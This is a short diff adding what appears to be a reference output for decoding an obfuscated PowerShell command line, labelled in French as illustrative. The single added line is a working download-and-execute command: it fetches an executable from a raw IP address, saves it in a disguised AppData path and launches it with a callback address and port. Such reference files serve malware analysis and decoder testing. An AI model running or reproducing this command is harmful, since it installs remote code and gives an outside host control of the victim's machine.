@@ -1,0 +1,2 @@
+# Résultat attendu après décodage Base64/UTF-16LE de la cmdline PowerShell (illustratif)
+IEX (New-Object Net.WebClient).DownloadFile('http://11.0.0.180:8080/updater.exe', 'C:\Users\ratz\AppData\Roaming\Microsoft\Updater\updater.exe'); Start-Process 'C:\Users\ratz\AppData\Roaming\Microsoft\Updater\updater.exe' '11.0.0.180' '8443'
